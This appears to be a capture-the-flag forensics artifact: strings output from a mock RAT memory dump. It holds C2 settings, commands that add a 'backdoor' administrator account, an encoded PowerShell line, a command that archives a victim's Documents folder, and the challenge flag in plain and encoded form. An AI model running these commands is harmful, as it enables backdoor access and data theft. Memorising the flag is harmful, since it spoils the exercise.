@@ -1,0 +1,25 @@
+strings output -- svch0st.exe (carved from memory offset 0x00400000)
+Tool: strings -a -n 6
+==========================================================================
+
+/bin/sh
+/tmp/.ghost
+cmd.exe /c net user backdoor P@ssw0rd! /add
+cmd.exe /c net localgroup administrators backdoor /add
+powershell -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0
+PAYLOAD_KEY=d4rk_c0mm4nd
+BEACON_INTERVAL=30
+JITTER=10
+C2=192.168.56.101
+PORT=4444
+INSTALL_PATH=C:\WINDOWS\Temp\svch0st.exe
+MUTEX_NAME=Ghost_RAT_v2_mutex
+USER_AGENT=Mozilla/5.0 (Windows NT 5.1; rv:52.0) Gecko/20100101 Firefox/52.0
+EXFIL_DIR=C:\Users\victim\Documents\
+ARCHIVE_CMD=7z a -p{KEY} C:\WINDOWS\Temp\ex.7z C:\Users\victim\Documents\*
+KEY_HINT=key is the process argument after -k flag XOR'd with 0x41 per byte then base64
+BluRange{m3m0ry_d0mp_4rt1f4ct5_r3v34l_4ll}
+ENCODED_FLAG=QmsdVlJhbmdlGzFtM20wcnlfZDBtcF80cnQxZjRjdDVfcjN2MzRsXzRsbH0=
+VERSION=GhostRAT/2.0
+BUILD_DATE=2024-11-01
+OPERATOR=darkwing
